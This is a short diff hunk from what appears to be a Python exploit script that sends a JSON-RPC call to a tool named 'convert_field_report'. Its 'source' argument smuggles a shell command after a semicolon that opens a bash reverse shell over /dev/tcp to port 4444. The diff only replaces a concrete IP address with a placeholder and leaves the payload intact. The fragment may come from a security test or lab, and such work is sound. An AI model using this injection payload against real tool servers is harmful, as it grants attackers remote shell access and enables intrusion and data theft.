@@ -488,7 +488,7 @@ payload = {
     "params": {
         "name": "convert_field_report",
         "arguments": {
-            "source": "x; bash -c 'bash -i >& /dev/tcp/10.0.74.52/4444 0>&1' #",
+            "source": "x; bash -c 'bash -i >& /dev/tcp/<IP_DA_MAQUINA>/4444 0>&1' #",
             "output_format": "html",
         },
     },
